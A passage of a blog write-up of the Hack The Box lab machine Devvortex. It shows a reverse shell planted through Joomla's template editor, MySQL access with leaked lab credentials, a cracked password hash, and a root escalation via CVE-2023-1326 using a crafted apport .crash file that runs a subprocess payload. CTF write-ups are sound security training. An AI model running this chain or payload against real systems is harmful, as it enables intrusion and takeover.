n.remove(); });"> </picture> </figure> <figure> <picture> <source class="responsive-img-srcset" srcset="/assets/img/devvortex-writeups/18-templates-atum-list-480.webp 480w,/assets/img/devvortex-writeups/18-templates-atum-list-800.webp 800w,/assets/img/devvortex-writeups/18-templates-atum-list-1400.webp 1400w," type="image/webp" sizes="95vw"></source> <img src="/assets/img/devvortex-writeups/18-templates-atum-list.png" class="img-fluid rounded z-depth-1" width="100%" height="auto" loading="lazy" onerror="this.onerror=null; document.querySelectorAll('.responsive-img-srcset').forEach(function (n) { n.remove(); });"> </picture> </figure> <p>this is the all the template files for the admin frontend we can modify the content of the file that is in it</p> <p>let’s try iject our shell in the error.php file</p> <figure> <picture> <source class="responsive-img-srcset" srcset="/assets/img/devvortex-writeups/19-atum-template-files-480.webp 480w,/assets/img/devvortex-writeups/19-atum-template-files-800.webp 800w,/assets/img/devvortex-writeups/19-atum-template-files-1400.webp 1400w," type="image/webp" sizes="95vw"></source> <img src="/assets/img/devvortex-writeups/19-atum-template-files.png" class="img-fluid rounded z-depth-1" width="100%" height="auto" loading="lazy" onerror="this.onerror=null; document.querySelectorAll('.responsive-img-srcset').forEach(function (n) { n.remove(); });"> </picture> </figure> <figure> <picture> <source class="responsive-img-srcset" srcset="/assets/img/devvortex-writeups/20-error-php-editor-480.webp 480w,/assets/img/devvortex-writeups/20-error-php-editor-800.webp 800w,/assets/img/devvortex-writeups/20-error-php-editor-1400.webp 1400w," type="image/webp" sizes="95vw"></source> <img src="/assets/img/devvortex-writeups/20-error-php-editor.png" class="img-fluid rounded z-depth-1" width="100%" height="auto" loading="lazy" onerror="this.onerror=null; document.querySelectorAll('.responsive-img-srcset').forEach(function (n) { n.remove(); });"> </picture> </figure> <p>the target url to run the .php revshell will be : http://dev.devvortex.htb/administrator/templates/atum/error.php</p> <figure> <picture> <source class="responsive-img-srcset" srcset="/assets/img/devvortex-writeups/21-reverse-shell-obtained-480.webp 480w,/assets/img/devvortex-writeups/21-reverse-shell-obtained-800.webp 800w,/assets/img/devvortex-writeups/21-reverse-shell-obtained-1400.webp 1400w," type="image/webp" sizes="95vw"></source> <img src="/assets/img/devvortex-writeups/21-reverse-shell-obtained.png" class="img-fluid rounded z-depth-1" width="100%" height="auto" loading="lazy" onerror="this.onerror=null; document.querySelectorAll('.responsive-img-srcset').forEach(function (n) { n.remove(); });"> </picture> </figure> <p>we have the shell let’s stabilyse the shell now</p> <p>before we need to know what version of python is on the target systeme with</p> <div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>which python
+which python2
+which python3
+</code></pre></div></div> <figure> <picture> <source class="responsive-img-srcset" srcset="/assets/img/devvortex-writeups/22-which-python3-480.webp 480w,/assets/img/devvortex-writeups/22-which-python3-800.webp 800w,/assets/img/devvortex-writeups/22-which-python3-1400.webp 1400w," type="image/webp" sizes="95vw"></source> <img src="/assets/img/devvortex-writeups/22-which-python3.png" class="img-fluid rounded z-depth-1" width="100%" height="auto" loading="lazy" onerror="this.onerror=null; document.querySelectorAll('.responsive-img-srcset').forEach(function (n) { n.remove(); });"> </picture> </figure> <p>we have python3 on the host now the command will be</p> <div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>python3 <span class="nt">-c</span> <span class="s2">"import pty ; pty.spawn('/bin/bash')"</span>
+</code></pre></div></div> <figure> <picture> <source class="responsive-img-srcset" srcset="/assets/img/devvortex-writeups/23-pty-spawn-480.webp 480w,/assets/img/devvortex-writeups/23-pty-spawn-800.webp 800w,/assets/img/devvortex-writeups/23-pty-spawn-1400.webp 1400w," type="image/webp" sizes="95vw"></source> <img src="/assets/img/devvortex-writeups/23-pty-spawn.png" class="img-fluid rounded z-depth-1" width="100%" height="auto" loading="lazy" onerror="this.onerror=null; document.querySelectorAll('.responsive-img-srcset').forEach(function (n) { n.remove(); });"> </picture> </figure> <p>we’ve connected as user puma on the target system</p> <p>but the stabilization is not finished yet now we need to hit the <code class="language-plaintext highlighter-rouge">Ctrl + Z</code> key and after that run <code class="language-plaintext highlighter-rouge">stty raw -echo; fg</code></p> <figure> <picture> <source class="responsive-img-srcset" srcset="/assets/img/devvortex-writeups/24-shell-stabilized-480.webp 480w,/assets/img/devvortex-writeups/24-shell-stabilized-800.webp 800w,/assets/img/devvortex-writeups/24-shell-stabilized-1400.webp 1400w," type="image/webp" sizes="95vw"></source> <img src="/assets/img/devvortex-writeups/24-shell-stabilized.png" class="img-fluid rounded z-depth-1" width="100%" height="auto" loading="lazy" onerror="this.onerror=null; document.querySelectorAll('.responsive-img-srcset').forEach(function (n) { n.remove(); });"> </picture> </figure> <p>now we have a stable shell</p> <p>let’s found that which user have a shell access to the host</p> <div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">grep </span>bash /etc/passwd
+</code></pre></div></div> <figure> <picture> <source class="responsive-img-srcset" srcset="/assets/img/devvortex-writeups/25-grep-bash-passwd-480.webp 480w,/assets/img/devvortex-writeups/25-grep-bash-passwd-800.webp 800w,/assets/img/devvortex-writeups/25-grep-bash-passwd-1400.webp 1400w," type="image/webp" sizes="95vw"></source> <img src="/assets/img/devvortex-writeups/25-grep-bash-passwd.png" class="img-fluid rounded z-depth-1" width="100%" height="auto" loading="lazy" onerror="this.onerror=null; document.querySelectorAll('.responsive-img-srcset').forEach(function (n) { n.remove(); });"> </picture> </figure> <p>on the host we have as root :</p> <ul> <li>logan</li> <li>root</li> </ul> <p>on the dev.devvortex endpoint i’ve found this file</p> <figure> <picture> <source class="responsive-img-srcset" srcset="/assets/img/devvortex-writeups/26-ls-dev-devvortex-dir-480.webp 480w,/assets/img/devvortex-writeups/26-ls-dev-devvortex-dir-800.webp 800w,/assets/img/devvortex-writeups/26-ls-dev-devvortex-dir-1400.webp 1400w," type="image/webp" sizes="95vw"></source> <img src="/assets/img/devvortex-writeups/26-ls-dev-devvortex-dir.png" class="img-fluid rounded z-depth-1" width="100%" height="auto" loading="lazy" onerror="this.onerror=null; document.querySelectorAll('.responsive-img-srcset').forEach(function (n) { n.remove(); });"> </picture> </figure> <p>let’s see inside</p> <figure> <picture> <source class="responsive-img-srcset" srcset="/assets/img/devvortex-writeups/27-configuration-php-480.webp 480w,/assets/img/devvortex-writeups/27-configuration-php-800.webp 800w,/assets/img/devvortex-writeups/27-configuration-php-1400.webp 1400w," type="image/webp" sizes="95vw"></source> <img src="/assets/img/devvortex-writeups/27-configuration-php.png" class="img-fluid rounded z-depth-1" width="100%" height="auto" loading="lazy" onerror="this.onerror=null; document.querySelectorAll('.responsive-img-srcset').forEach(function (n) { n.remove(); });"> </picture> </figure> <p>we have a db called joom that use the creds we found</p> <p>let’s try to connect to it :</p> <div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>mysql <span class="nt">-u</span> lewis <span class="nt">-pP4ntherg0t1n5r3c0n</span><span class="c">## joomla</span>
+</code></pre></div></div> <figure> <picture> <source class="responsive-img-srcset" srcset="/assets/img/devvortex-writeups/28-mysql-connected-480.webp 480w,/assets/img/devvortex-writeups/28-mysql-connected-800.webp 800w,/assets/img/devvortex-writeups/28-mysql-connected-1400.webp 1400w," type="image/webp" sizes="95vw"></source> <img src="/assets/img/devvortex-writeups/28-mysql-connected.png" class="img-fluid rounded z-depth-1" width="100%" height="auto" loading="lazy" onerror="this.onerror=null; document.querySelectorAll('.responsive-img-srcset').forEach(function (n) { n.remove(); });"> </picture> </figure> <p>we are connected our goal now is to retrieve user logan hash and try decoded it after use the de-hashe password to log as him</p> <p>now we need to discover all the tables that are in the database with <code class="language-plaintext highlighter-rouge">show tables</code> command</p> <figure> <picture> <source class="responsive-img-srcset" srcset="/assets/img/devvortex-writeups/29-show-tables-480.webp 480w,/assets/img/devvortex-writeups/29-show-tables-800.webp 800w,/assets/img/devvortex-writeups/29-show-tables-1400.webp 1400w," type="image/webp" sizes="95vw"></source> <img src="/assets/img/devvortex-writeups/29-show-tables.png" class="img-fluid rounded z-depth-1" width="100%" height="auto" loading="lazy" onerror="this.onerror=null; document.querySelectorAll('.responsive-img-srcset').forEach(function (n) { n.remove(); });"> </picture> </figure> <p><code class="language-plaintext highlighter-rouge">our target table will be sd4fg_users</code></p> <p>let’e print out his content</p> <figure> <picture> <source class="responsive-img-srcset" srcset="/assets/img/devvortex-writeups/30-select-users-table-480.webp 480w,/assets/img/devvortex-writeups/30-select-users-table-800.webp 800w,/assets/img/devvortex-writeups/30-select-users-table-1400.webp 1400w," type="image/webp" sizes="95vw"></source> <img src="/assets/img/devvortex-writeups/30-select-users-table.png" class="img-fluid rounded z-depth-1" width="100%" height="auto" loading="lazy" onerror="this.onerror=null; document.querySelectorAll('.responsive-img-srcset').forEach(function (n) { n.remove(); });"> </picture> </figure> <p>we have the user logan hash now let’s find the hash algorithm and try to break it</p> <figure> <picture> <source class="responsive-img-srcset" srcset="/assets/img/devvortex-writeups/31-hashcat-crack-480.webp 480w,/assets/img/devvortex-writeups/31-hashcat-crack-800.webp 800w,/assets/img/devvortex-writeups/31-hashcat-crack-1400.webp 1400w," type="image/webp" sizes="95vw"></source> <img src="/assets/img/devvortex-writeups/31-hashcat-crack.png" class="img-fluid rounded z-depth-1" width="100%" height="auto" loading="lazy" onerror="this.onerror=null; document.querySelectorAll('.responsive-img-srcset').forEach(function (n) { n.remove(); });"> </picture> </figure> <p>loagan password is : tequieromucho let’s try to initiate a ssh connection with this information</p> <figure> <picture> <source class="responsive-img-srcset" srcset="/assets/img/devvortex-writeups/32-ssh-logan-success-480.webp 480w,/assets/img/devvortex-writeups/32-ssh-logan-success-800.webp 800w,/assets/img/devvortex-writeups/32-ssh-logan-success-1400.webp 1400w," type="image/webp" sizes="95vw"></source> <img src="/assets/img/devvortex-writeups/32-ssh-logan-success.png" class="img-fluid rounded z-depth-1" width="100%" height="auto" loading="lazy" onerror="this.onerror=null; document.querySelectorAll('.responsive-img-srcset').forEach(function (n) { n.remove(); });"> </picture> </figure> <p>we have the session now let’s enumarate user permissions</p> <figure> <picture> <source class="responsive-img-srcset" srcset="/assets/img/devvortex-writeups/33-sudo-l-480.webp 480w,/assets/img/devvortex-writeups/33-sudo-l-800.webp 800w,/assets/img/devvortex-writeups/33-sudo-l-1400.webp 1400w," type="image/webp" sizes="95vw"></source> <img src="/assets/img/devvortex-writeups/33-sudo-l.png" class="img-fluid rounded z-depth-1" width="100%" height="auto" loading="lazy" onerror="this.onerror=null; document.querySelectorAll('.responsive-img-srcset').forEach(function (n) { n.remove(); });"> </picture> </figure> <p>we have the permission on the host to run as root without providing a password /usr/bin/apport-cli so let’s search on web or https://gtfobins.github.io/ if we can exploit that to gain root access</p> <p>on https://gtfobins.github.io/ i found nothing i can exploit but with some research i found this CVE-2023-1326 you can get the POC here https://github.com/diego-tella/CVE-2023-1326-PoC</p> <h2 id="cve-2023-1326-description">CVE-2023-1326 Description</h2> <p>A privilege escalation attack was found in apport-cli 2.26.0 and earlier which is similar to CVE-2023-26604. If a system is specially configured to allow unprivileged users to run sudo apport-cli, less is configured as the pager, and the terminal size can be set: a local attacker can escalate privilege.</p> <p>for this i will just use a file with a .crash extension containing this</p> <div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="n">ProblemType</span><span class="p">:</span> <span class="n">Bug</span>
+<span class="n">ExecutablePath</span><span class="p">:</span> <span class="o">/</span><span class="n">usr</span><span class="o">/</span><span class="nb">bin</span><span class="o">/</span><span class="nb">file</span><span class="o">-</span><span class="n">roller</span>
+<span class="n">Stacktrace</span><span class="p">:</span>
+<span class="bp">None</span>
+<span class="n">CrashDB</span><span class="p">:</span> <span class="p">{</span><span class="sh">'</span><span class="s">impl</span><span class="sh">'</span><span class="p">:</span> <span class="sh">'</span><span class="s">memory</span><span class="sh">'</span><span class="p">,</span> <span class="sh">'</span><span class="s">crash_config</span><span class="sh">'</span><span class="p">:</span> <span class="nf">exec</span><span class="p">(</span><span class="sh">"""</span><span class="s">
+import subprocess
+payload_cmd = </span><span class="sh">"</span><span class="s">pkill -9 apport; gnome-calculator</span><span class="sh">"</span><span class="s">
+subprocess.Popen(payload_cmd, shell=True)
+</span><span class="sh">"""</span><span class="p">,</span> <span class="p">{})</span> <span class="p">}</span>
+</code></pre></div></div> <p>once done i’ll run</p> <div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">sudo</span> /usr/bin/apport-cli <span class="nt">-c</span> test.crash
+</code></pre></div></div> <figure> <picture> <source class="responsive-img-srcset" srcset="/assets/img/devvortex-writeups/34-apport-cli-menu-480.webp 480w,/assets/img/devvortex-writeups/34-apport-cli-menu-800.webp 800w,/assets/img/devvortex-writeups/34-apport-cli-menu-1400.webp 1400w," type="image/webp" sizes="95vw"></source> <img src="/assets/img/devvortex-writeups/34-apport-cli-menu.png" class="img-fluid rounded z-depth-1" width="100%" height="auto" loading="lazy" onerror="this.onerror=null; document.querySelectorAll('.responsive-img-srcset').forEach(function (n) { n.remove(); });"> </picture> </figure> <p>now we wile choose V and and we will have to run the !bash command in the box that will appear once run we will have a root shell</p> <figure> <picture> <source class="responsive-img-srcset" srcset="/assets/img/devvortex-writeups/35-crashdb-bash-escape-1-480.webp 480w,/assets/img/devvortex-writeups/35-crashdb-bash-escape-1-800.webp 800w,/assets/img/devvortex-writeups/35-crashdb-bash-escape-1-1400.webp 1400w," type="image/webp" sizes="95vw"></source> <img src="/assets/img/devvortex-writeups/35-crashdb-bash-escape-1.png" class="img-fluid rounded z-depth-1" width="100%" height="auto" loading="lazy" onerror="this.onerror=null; document.querySelectorAll('.responsive-img-srcset').forEach(function (n) { n.remove(); });"> </picture> </figure> <figure> <picture> <source class="responsive-img-srcset" srcset="/assets/img/devvortex-writeups/36-crashdb-bash-escape-2-480.webp 480w,/assets/img/devvortex-writeups/36-crashdb-bash-escape-2-800.webp 800w,/assets/img/devvortex-writeups/36-crashdb-bash-escape-2-1400.webp 1400w," type="image/webp" sizes="95vw"></source> <img src="/assets/img/devvortex-writeups/36-crashdb-bash-escape-2.png" class="img-fluid rounded z-depth-1" width="100%" height="auto" loading="lazy" onerror="this.onerror=null; document.querySelectorAll('.responsive-img-srcset').forEach(function (n) { n.remove(); });"> </picture> </figure> <figure> <picture> <source class="responsive-img-srcset" srcset="/assets/img/devvortex-writeups/37-root-shell-480.webp 480w,/assets/img/devvortex-writeups/37-root-shell-800.webp 800w,/assets/img/devvortex-writeups/37-root-shell-1400.webp 1400w," type="image/webp" sizes="95vw"></source> <img src="/assets/img/devvortex-writeups/37-root-shell.png" class="img-fluid rounded z-depth-1" width="100%" height="auto" loading="lazy" onerror="this.onerror=null; document.querySelectorAll('.responsive-img-srcset').forEach(function (n) { n.remove(); });"> </picture> </figure> <p>we are roooot !!!! &lt;/content&gt;</p> </div> </article> <div id="giscus_thread" style="max-width: 930px; margin: 0 auto;"> <br> <script>
+    (function setupGiscus() {
+      function determineGiscusTheme() {
+        var theme = localStorage.getItem("theme") || document.documentElement.getAttribute("data-theme") || "system";
+if (theme === "dark") return "dark";
+if (theme === "light") return "light";
+var prefersDark = window.matchMedia("(prefers-color-scheme: dark)").matches;
+return prefersDark ? "dark" : "light";
+
+      }
+
+      var giscusTheme = determineGiscusTheme();
+      var attrs = {
+        src: "https://giscus.app/client.js",
+        "data-repo": "Pucci-07/pucci-07.github.io",
+        "data-repo-id": "R_kgDOUXnUNw",
+        "data-category": "General",
+        "data-category-id": "DIC_kwDOUXnUN84DGMIV",
+        "data-mapping": "pathname",
+        "data-strict": "0",
+        "data-reactions-enabled": "1",
+        "data-emit-metadata": "",
+        "data-input-position": "bottom",
+        "data-theme": giscusTheme,
+        "data-lang": "en",
+        crossorigin: "anonymous",
+        async: true
+      };
+
+      var giscusScript = document.createElement("script");
+      Object.entries(attrs).forEach(function(entry) { giscusScript.setAttribute(entry[0], entry[1]); });
+      var host = document.getElementById("giscus_thread");
+      if (host) host.appendChild(giscusScript);
+    })();
+  </script> <noscript> Please enable JavaScript to view the <a href="http://giscus.app/?ref_noscript" rel="external nofollow noopener" target="_blank">comments powered by giscus.</a> </noscript> </div> </div> </div> <footer class="fixed-bottom" role="contentinfo"> <div class="container mt-0"> © Copyright 2026 Tchamiye Lidao TCHENDIE. Powered by <a href="https://jekyllrb.com/" target="_blank" rel="external nofollow noopener">Jekyll</a> with <a href="https://github.com/alshedivat/al-folio" rel="external nofollow noopener" target="_blank">al-folio</a> theme. Hosted by <a href="https://pages.github.com/" target="_blank" rel="external nofollow noopener">GitHub Pages</a>. Photos from <a href="https://unsplash.com" target="_blank" rel="external nofollow noopener">Unsplash</a>. </div> </footer> <script>
+  window.alFolio = {
+    compatBootstrap: false
+  };
+</script> <script src="/assets/js/nav-toggle.js?v=141bd79a73ebc0f0b6ea58e440ae79fc"></script> <script defer src="https://cdn.jsdelivr.net/npm/masonry-layout@4.2.2/dist/masonry.pkgd.min.js" integrity="sha256-Nn1q/fx0H7SNLZMQ5Hw5JLaTRZp0yILA/FRexe19VdI=" crossorigin="anonymous"></script> <script defer src="https://cdn.jsdelivr.net/npm/imagesloaded@5.0.0/imagesloaded.pkgd.min.js" integrity="sha256-htrLFfZJ6v5udOG+3kNLINIKh2gvoKqwEhHYfTTMICc=" crossorigin="anonymous"></script> <script defer src="/assets/js/masonry.js?v=e49affc7bd2646f6acdad1dbe02c2359" type="text/javascript"></script> <script defer type="text/javascript" id="MathJax-script" src="https://cdn.jsdelivr.net/npm/mathjax@3.2.2/es5/tex-mml-chtml.js" integrity="sha256-MASABpB4tYktI2Oitl4t+78w/lyA+D7b/s9GEP0JOGI=" crossorigin="anonymous"></script> <script src="/assets/al_math/js/mathjax-setup.js"></script> <script src="/assets/js/tooltips-setup.js?v=fe487e99db6c43751e6e7bdb2d6a0611"></script> <script src="/assets/js/no_defer.js?v=53b1b1a645525975c963ce8bf8bfefcf"></script> <script defer src="/assets/js/common.js?v=87baac90f765f2f3362dcf6aaf312a8a"></script> <script defer src="/assets/js/copy_code.js?v=c8a01c11a92744d44b093fc3bda915df" type="text/javascript"></script> <script defer src="/assets/js/jupyter_new_tab.js?v=896d254890d9b47f0281f63bfccf0dee"></script> <script async src="https://d1bxh8uas1mnw7.cloudfront.net/assets/embed.js"></script> <script async src="https://badge.dimensions.ai/badge.js"></script> <script defer src="https://cdn.jsdelivr.net/npm/medium-zoom@1.1.0/dist/medium-zoom.min.js" integrity="sha256-ZgMyDAIYDYGxbcpJcfUnYwNevG/xi9OHKaR/8GK+jWc=" crossorigin="anonymous"></script> <script defer src="/assets/al_img_tools/js/zoom.js"></script> <script defer src="/assets/js/progress-bar.js?v=499464c5c63ced6cf7ad62509f1e2610" type="text/javascript"></script> <script src="https://cdn.jsdelivr.net/npm/vanilla-back-to-top@7.2.1/dist/vanilla-back-to-top.min.js" integrity="sha256-uMJJ3EoTyfRBoTbR+lrfu1uRQ87RZG8AR3cVNuQVeFg=" crossorigin="anonymous"></script> <script>
+    addBackToTop();
+  </script> <script type="module" src="/assets/al_search/js/search/ninja-keys.min.js"></script> <ninja-keys hidebreadcrumbs noautoloadmdicons placeholder="Type to start searching"></ninja-keys> <script src="/assets/al_search/js/search-setup.js"></script> <script>
+// get the ninja-keys element
+const ninja = document.querySelector('ninja-keys');
+
+// add the home and posts menu items
+ninja.data = [{
+    id: "nav-about",
+    title: "about",
+    section: "Navigation",
+    handler: () => {
+      window.location.href = "/";
+    },
+  },{id: "nav-blog",
+          title: "blog",
+          description: "",
+          section: "Navigation",
+          handler: () => {
+            window.location.href = "/blog/";
+          },
+        },{id: "nav-write-ups",
+          title: "write-ups",
+          description: "Cybersecurity write-ups, grouped by platform and target.",
+          section: "Navigation",
+          handler: () => {
+            window.location.href = "/writeups/";
+          },
+        },{id: "nav-projects",
+          title: "projects",
+          description: "A growing collection of your cool projects.",
+          section: "Navigation",
+          handler: () => {
+            window.location.href = "/projects/";
+          },
+        },{id: "nav-repositories",
+          title: "repositories",
+          description: "Edit the `_data/repositories.yml` and change the `github_users` and `github_repos` lists to include your own GitHub profile and repositories.",
+          section: "Navigation",
+          handler: () => {
+            window.location.href = "/repositories/";
+          },
+        },{id: "nav-cv",
+          title: "CV",
+          description: "This is a description of the page. You can modify it in &#39;_pages/cv.md&#39;. You can also change or remove the top pdf download button.",
+          section: "Navigation",
+          handler: () => {
+            window.location.href = "/cv/";
+          },
+        },{id: "nav-teaching",
+          title: "teaching",
+          description: "Course materials, schedules, and resources for classes taught.",
+          section: "Navigation",
+          handler: () => {
+            window.location.href = "/teaching/";
+          },
+        },{id: "post-htb-devvortex-write-up",
+        
+          title: "HTB Devvortex Write-up",
+        
+        description: "Walkthrough de la machine Devvortex : fuite d&#39;infos non authentifiée Joomla 4.2.6, RCE via l&#39;éditeur de template, craquage de hash bcrypt, et privesc via une règle sudo apport-cli vulnérable.",
+        section: "Posts",
+        handler: () => {
+          
+            window.location.href = "/blog/2026/htb-devvortex-writeup-fr/";
+          
+        },
+      },{id: "post-htb-devvortex-write-up",
+        
+          title: "HTB Devvortex Write-up",
+        
+        description: "A walkthrough of the Devvortex machine, covering a Joomla 4.2.6 unauthenticated info-leak, a template-editor RCE, a bcrypt hash crack, and a privesc via a vulnerable apport-cli sudo rule.",
+        section: "Posts",
+        handler: () => {
+          
+            window.location.href = "/blog/2026/htb-devvortex-writeup-en/";
+          
+        },
+      },{id: "post-sau-write-up-fr",
+        
+          title: "Sau — Write-up (FR)",
+        
+        description: "Retour d’expérience sur la machine Sau : SSRF via Request Baskets, exploitation de Maltrail et élévation de privilèges via systemd.",
+        section: "Posts",
+        handler: () => {
+          
+            window.location.href = "/blog/2026/htb-sau-writeup-fr/";
+          
+        },
+      },{id: "post-sau-write-up-en",
+        
+          title: "Sau — Write-up (EN)",
+        
+        description: "A walkthrough of the Sau machine, covering SSRF through Request Baskets, Maltrail exploitation, and a systemd privilege escalation.",
+        section: "Posts",
+        handler: () => {
+          
+            window.location.href = "/blog/2026/htb-sau-writeup-en/";
+          
+        },
+      },{id: "post-baby-write-up-fr",
+        
+          title: "Baby — Write-up (FR)",
+        
+        description: "Une ou deux phrases : le sujet de la box/room et la technique clé.",
+        section: "Posts",
+        handler: () => {
+          
+            window.location.href = "/blog/2026/htb-baby-writeup-fr/";
+          
+        },
+      },{id: "post-baby-write-up-en",
+        
+          title: "Baby — Write-up (EN)",
+        
+        description: "One or two sentences: what this box/room is about and the key technique.",
+        section: "Posts",
+        handler: () => {
+          
+            window.location.href = "/blog/2026/htb-baby-writeup-en/";
+          
+        },
+      },{id: "post-write-up-tryhackme-attacktive-directory",
+        
+          title: "Write-up TryHackMe Attacktive Directory",
+        
+        description: "Parcours de la room Attacktive Directory : reconnaissance AD, compte Kerberos sans pré-authentification, partage SMB et privilèges de réplication.",
+        section: "Posts",
+        handler: () => {
+          
+            window.location.href = "/blog/2026/thm-attacktive-directory-writeup-fr/";
+          
+        },
+      },{id: "post-tryhackme-attacktive-directory-write-up",
+        
+          title: "TryHackMe Attacktive Directory Write-up",
+        
+        description: "An Attacktive Directory walkthrough: AD reconnaissance, a Kerberos account without pre-authentication, an SMB share, and replication privileges.",
+        section: "Posts",
+        handler: () => {
+          
+            window.location.href = "/blog/2026/thm-attacktive-directory-writeup-en/";
+          
+        },
+      },{id: "post-write-up-htb-timelapse",
+        
+          title: "Write-up HTB Timelapse",
+        
+        description: "Parcours détaillé sur Timelapse : partages SMB, certificat WinRM, secrets exposés dans l’historique PowerShell et configuration LAPS.",
+        section: "Posts",
+        handler: () => {
+          
+            window.location.href = "/blog/2026/htb-timelapse-writeup-fr/";
+          
+        },
+      },{id: "post-htb-timelapse-write-up",
+        
+          title: "HTB Timelapse Write-up",
+        
+        description: "A detailed Timelapse walkthrough: SMB shares, WinRM certificates, exposed PowerShell history, and LAPS permissions.",
+        section: "Posts",
+        handler: () => {
+          
+            window.location.href = "/blog/2026/htb-timelapse-writeup-en/";
+          
+        },
+      },{id: "post-write-up-htb-knife",
+        
+          title: "Write-up HTB Knife",
+        
+        description: "Retour d’expérience sur la machine Knife : reconnaissance web, ancienne version de développement de PHP et permissions sudo trop larges.",
+        section: "Posts",
+        handler: () => {
+          
+            window.location.href = "/blog/2026/htb-knife-writeup-fr/";
+          
+        },
+      },{id: "post-htb-knife-write-up",
+        
+          title: "HTB Knife Write-up",
+        
+        description: "A walkthrough of the Knife machine, covering web reconnaissance, an old PHP development build, and overly broad sudo permissions.",
+        section: "Posts",
+        handler: () => {
+          
+            window.location.href = "/blog/2026/htb-knife-writeup-en/";
+          
+        },
+      },{id: "post-basic-sql-injection-hackviser-lab",
+        
+          title: "Basic SQL Injection — Hackviser Lab",
+        
+        description: "Bypassing a SQL-injection-vulnerable login page on a Hackviser lab, retrieving a target user&#39;s email address.",
+        section: "Posts",
+        handler: () => {
+          
+            window.location.href = "/blog/2026/sqli-hackviser/";
+          
+        },
+      },{id: "post-command-injection-practice-dns-lookup-tool",
+        
+          title: "Command Injection Practice — DNS Lookup Tool",
+        
+        description: "Bypassing a blacklist-based WAF on a vulnerable DNS lookup tool to achieve command injection and read source code.",
+        section: "Posts",
+        handler: () => {
+          
+            window.location.href = "/blog/2026/command-injection-practice/";
+          
+        },
+      },{id: "post-write-up-htb-devhub-season-11",
+        
+          title: "Write-up HTB DevHub (Season 11)",
+        
+        description: "RCE sur MCPJam Inspector, mouvement latéral via Jupyter/websocat et privilege escalation root via un endpoint caché d&#39;un serveur MCP interne.",
+        section: "Posts",
+        handler: () => {
+          
+            window.location.href = "/blog/2026/htb-devhub-writeup-fr/";
+          
+        },
+      },{id: "post-htb-devhub-write-up-season-11",
+        
+          title: "HTB DevHub Write-up (Season 11)",
+        
+        description: "RCE on MCPJam Inspector, lateral movement via Jupyter/websocat, and root privilege escalation through a hidden endpoint on an internal MCP server.",
+        section: "Posts",
+        handler: () => {
+          
+            window.location.href = "/blog/2026/htb-devhub-writeup-en/";
+          
+        },
+      },{id: "post-google-gemini-updates-flash-1-5-gemma-2-and-project-astra",
+        
+          title: 'Google Gemini updates: Flash 1.5, Gemma 2 and Project Astra <svg width="1.2rem" height="1.2rem" top=".5rem" viewBox="0 0 40 40" xmlns="http://www.w3.org/2000/svg"><path d="M17 13.5v6H5v-12h6m3-3h6v6m0-6-9 9" class="icon_svg-stroke" stroke="#999" stroke-width="1.5" fill="none" fill-rule="evenodd" stroke-linecap="round" stroke-linejoin="round"></path></svg>',
+        
+        description: "We’re sharing updates across our Gemini family of models and a glimpse of Project Astra, our vision for the future of AI assistants.",
+        section: "Posts",
+        handler: () => {
+          
+            window.open("https://blog.google/technology/ai/google-gemini-update-flash-ai-assistant-io-2024/", "_blank");
+          
+        },
+      },{id: "post-displaying-external-posts-on-your-al-folio-blog",
+        
+          title: 'Displaying External Posts on Your al-folio Blog <svg width="1.2rem" height="1.2rem" top=".5rem" viewBox="0 0 40 40" xmlns="http://www.w3.org/2000/svg"><path d="M17 13.5v6H5v-12h6m3-3h6v6m0-6-9 9" class="icon_svg-stroke" stroke="#999" stroke-width="1.5" fill="none" fill-rule="evenodd" stroke-linecap="round" stroke-linejoin="round"></path></svg>',
+        
+        description: "",
+        section: "Posts",
+        handler: () => {
+          
+            window.open("https://medium.com/@al-folio/displaying-external-posts-on-your-al-folio-blog-b60a1d241a0a?source=rss-17feae71c3c4------2", "_blank");
+          
+        },
+      },{id: "news-ipnet-jpope-2026-first-place",
+          title: 'IPNET JPOPE 2026 — First Place',
+          description: "",
+          section: "News",handler: () => {
+              window.location.href = "/news/ipnet-jpope-2026-first-place/";
+            },},{id: "projects-honeypot-project",
+          title: 'Honeypot project',
+          description: "AI-powered honeypot that captured a real attacker session — IPNET JPOPE 2026, first place",
+          section: "Projects",handler: () => {
+              window.location.href = "/projects/1_project/";
+            },},{id: "teachings-sql-injection-amp-database-enumeration",
+          title: 'SQL Injection &amp;amp; Database Enumeration',
+          description: "A hands-on course on identifying and exploiting SQL injection vulnerabilities, with a focus on systematic database enumeration across MySQL, PostgreSQL, MSSQL, Oracle, and SQLite.",
+          section: "Teachings",handler: () => {
+              window.location.href = "/teachings/sql-injection-enumeration/";
+            },},{
+        id: 'social-email',
+        title: 'email',
+        section: 'Socials',
+        handler: () => {
+          window.open("mailto:%74%63%68%65%6E%64%69%65%79%76%65%73@%67%6D%61%69%6C.%63%6F%6D", "_blank");
+        },
+      },{
+        id: 'social-github',
+        title: 'GitHub',
+        section: 'Socials',
+        handler: () => {
+          window.open("https://github.com/Pucci-07", "_blank");
+        },
+      },{
+        id: 'social-linkedin',
+        title: 'LinkedIn',
+        section: 'Socials',
+        handler: () => {
+          window.open("https://www.linkedin.com/in/tchamiye-lidao-tchendie-881228374", "_blank");
+        },
+      },{
+        id: 'social-rss',
+        title: 'RSS Feed',
+        section: 'Socials',
+        handler: () => {
+          window.open("/feed.xml", "_blank");
+        },
+      },{
+      id: 'light-theme',
+      title: 'Change theme to light',
+      description: 'Change the theme of the site to Light',
+      section: 'Theme',
+      handler: () => {
+        setThemeSetting("light");
+      },
+    },
+    {
+      id: 'dark-theme',
+      title: 'Change theme to dark',
+      description: 'Change the theme of the site to Dark',
+      section: 'Theme',
+      handler: () => {
+        setThemeSetting("dark");
+      },
+    },
+    {
+      id: 'system-theme',
+      title: 'Use system default theme',
+      description: 'Change the theme of the site to System Default',
+      section: 'Theme',
+      handler: () => {
+        setThemeSetting("system");
+      },
+    },];
+
+</script> <script src="/assets/al_search/js/shortcut-key.js"></script> </body> </html>
